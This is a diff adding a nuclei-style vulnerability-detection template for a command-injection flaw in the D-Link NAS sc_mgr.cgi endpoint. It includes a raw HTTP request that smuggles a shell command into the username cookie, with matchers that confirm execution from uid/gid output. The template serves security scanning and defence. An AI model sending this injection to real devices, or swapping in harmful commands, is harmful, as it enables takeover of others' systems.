@@ -1,0 +1,38 @@
+id: dlink-nas-rce
+name: D-Link NAS `sc_mgr.cgi` - Remote Code Execution
+author: adeljck
+severity: critical
+description: The D-Link NAS interface sc_mgr.cgi contains a command execution vulnerability that allows attackers to execute arbitrary commands on the device, potentially leading to unauthorized access or control over the system.
+tags:
+- dlink
+- nas
+- rce
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-78
+  remediation: 'To remediate this vulnerability, ensure that the device firmware is updated to the latest version provided by the manufacturer. Additionally, consider implementing network segmentation and firewall rules to restrict unauthorized access to the device.
+
+    '
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /cgi-bin/sc_mgr.cgi?cmd=SC_Get_Info HTTP/1.1
+
+    Host: {{Host}}
+
+    Cookie: username=''& id &'';
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    condition: and
+    regex:
+    - (?-ms:uid=([0-9(a-z)]+) gid=([0-9(a-z)]+))
+    - (?-ms:404 not found)
+  - type: status
+    status:
+    - 200
